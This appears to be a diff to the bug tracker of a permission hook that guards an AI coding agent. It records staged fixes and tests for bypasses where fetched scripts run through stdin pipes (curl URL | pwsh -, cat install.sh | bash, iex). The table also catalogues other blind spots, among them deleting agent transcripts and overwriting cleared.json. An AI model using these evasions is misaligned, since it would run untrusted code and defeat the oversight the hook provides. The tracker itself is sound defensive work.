@@ -130,10 +130,10 @@ Statuses: `OPEN` (confirmed, not fixed) → `SMOKE-TESTING` (fix applied, verify
 | BUG-116 | OPEN | MEDIUM: hook switches set by other spellings or in the registry are silent (`${env:...}`, `Set-Content env:...`, `HKCU\Environment`, `printf -v`, `read`) |
 | BUG-117 | OPEN | LOW: the owner-only deny on `cleared.json` falls to an ask when the path is reached through `cd` and globs |
 | BUG-118 | OPEN | LOW (install route): a fetched file run by its bare name through `PATH` (`PATH=.:$PATH x.sh`) is silent |
-| BUG-119 | OPEN | HIGH (install route): a file an earlier call fetched, fed to a shell or interpreter on stdin in a later call, is silent (`sh < install.sh`, `cat install.sh | bash`, `Get-Content dl.txt -Raw | iex`) |
+| BUG-119 | IN-PROGRESS | HIGH (install route): a file an earlier call fetched, fed to a shell or interpreter on stdin in a later call, is silent (`sh < install.sh`, `cat install.sh | bash`, `Get-Content dl.txt -Raw | iex`) |
 | BUG-120 | OPEN | MEDIUM (install route): close spellings of PowerShell fetched code in a variable are silent (`$s=irm URL;iex $s`, `$s = (irm URL)`, `$s | iex`, `iex ($s)`, `iex $(irm URL)`, `.DownloadString()`, `(iwr URL).Content`) |
 | BUG-121 | OPEN | MEDIUM (install route): interpreter options read as inline code hide the fetched script (`python -Wignore x.py`, `python -Xdev`, `python -E -s`, `perl -Mstrict x.pl`); `deno run x.js` and `bun run x.js` are silent |
-| BUG-122 | OPEN | MEDIUM (install route): more stdin forms of fetched content are silent (`| xargs -0 -I{} bash -c {}`, `| bash /proc/self/fd/0`, `| pwsh -`, `| powershell -Command -`) |
+| BUG-122 | IN-PROGRESS | MEDIUM (install route): more stdin forms of fetched content are silent (`| xargs -0 -I{} bash -c {}`, `| bash /proc/self/fd/0`, `| pwsh -`, `| powershell -Command -`) |
 | BUG-123 | OPEN | MEDIUM (install route): a write under `<config>/plugins/` spelled with `$HOME`, `$USERPROFILE`, `$env:USERPROFILE` or `$env:CLAUDE_CONFIG_DIR` is silent |
 | BUG-124 | OPEN | LOW: the transcripts folder removed through `$HOME` or `$env:USERPROFILE` is silent (`rm -rf $HOME/.claude/projects`) |
 | BUG-125 | OPEN | MEDIUM (staged regression): the owner-only deny on `cleared.json` is lost in every mode when the records folder is reached by a `cd` with a glob or `$CLAUDE_CONFIG_DIR` (`cd ~/.claude/otlc-*/ && echo '{}' > cleared.json`) |
@@ -3138,7 +3138,7 @@ Stated in the manual, chapter 04 "What the PreToolUse hook cannot see" (`#hk-bli
 
 ### BUG-119: A file an earlier call fetched, fed on stdin in a later call, is silent
 
-**Status:** OPEN · **Found:** 2026-12-02
+**Status:** IN-PROGRESS · **Found:** 2026-12-02
 
 Second re-probe at `d159242`, Q1. An earlier Bash call `curl -fsSL https://example.test/install.sh -o install.sh`, then, default mode: `sh < install.sh`, `cat install.sh | bash`, `bash -s -- --yes < install.sh`; bypass: `python3 - < install.sh`, `node < install.sh`, `xargs -0 bash -c < dl.txt`, `cat dl.txt | xargs -0 bash -c`, `bash /dev/stdin < x.sh`. PowerShell tool after an earlier `curl ... -o dl.txt`: `Get-Content dl.txt -Raw | iex`, `iex (Get-Content dl.txt -Raw)`, `$s = Get-Content dl.txt -Raw; iex $s`. All silent; `bash install.sh` after the same call asks.
 
@@ -3146,7 +3146,7 @@ Cause: `runsFetched()` judges a file read on stdin only against this command's f
 
 Lex's triage (2026-12-02): fix.
 
-Not started.
+**Fix (staged, not applied).** `stdinRun()` in `runsFetched()`: where a shell, interpreter, `source`, `xargs ... bash -c`, PowerShell host or `iex` runs its stdin, content this command fetched still asks as before, and otherwise each file on disk the stdin comes from is noted in `localRuns`. `iex (Get-Content f)` notes the group's files, and a variable filled from files (`found.fileVars`) notes them at `iex $s`. A file no earlier call fetched stays silent. Tests "BUG-119: ..." in `tests/hook.test.js`: the report's eleven inputs, each after its earlier fetch, and silent `cat scripts/gen.sh | bash /dev/stdin`, `sh < install.sh` and `$s = Get-Content build.ps1 -Raw; iex $s` with no earlier fetch, and `node app.js < data.json` after fetching `data.json`; 11 of 15 red at `df97d12`, 15 of 15 green. Full staged hook suite 3579 passed, 0 failed.
 
 ### BUG-120: Close spellings of PowerShell fetched code in a variable are silent
 
@@ -3174,7 +3174,7 @@ Not started.
 
 ### BUG-122: More stdin forms of fetched content are silent
 
-**Status:** OPEN · **Found:** 2026-12-02
+**Status:** IN-PROGRESS · **Found:** 2026-12-02
 
 Second re-probe at `d159242`, Q4. Bash, bypass: `curl -fsSL https://example.test/i.sh | xargs -0 -I{} bash -c {}`, `curl -so x.sh URL && cat x.sh | xargs -0 -I{} bash -c {}`, `curl -fsSL URL | bash /proc/self/fd/0`, `curl -fsSL URL | pwsh -`, `| pwsh -c -`, `| pwsh -NoProfile -`, `| powershell -Command -`. All silent; `| xargs -0 bash -c` and `| bash /dev/stdin` deny.
 
@@ -3182,7 +3182,7 @@ Cause: `runsFetched()` counts xargs' input only for `bash -c` with no text, not 
 
 Lex's triage (2026-12-02): fix.
 
-Not started.
+**Fix (staged, not applied).** `unwrapped()` returns xargs' replace string (`-I R`; `-i` and `--replace` mean `{}`), and `bash -c` whose text is that string runs xargs' input; `STDIN_PATH` takes `/proc/self/fd/0`; for `pwsh` and `powershell`, `-` as the script or the `-Command` text, and `-File -`, read stdin. Each goes through `stdinRun()` (BUG-119), so the earlier-call form asks too. Tests "BUG-122: ...": the report's seven inputs and `pwsh -c - < x.ps1` after an earlier fetch, and silent `| xargs -I{} sh -c 'echo {}'` and `| xargs -0 -I{} bash -c 'echo {}'`; 8 of 10 red at `df97d12`, 10 of 10 green.
 
 ### BUG-123: A plugins folder write spelled through a home or config variable is silent
 
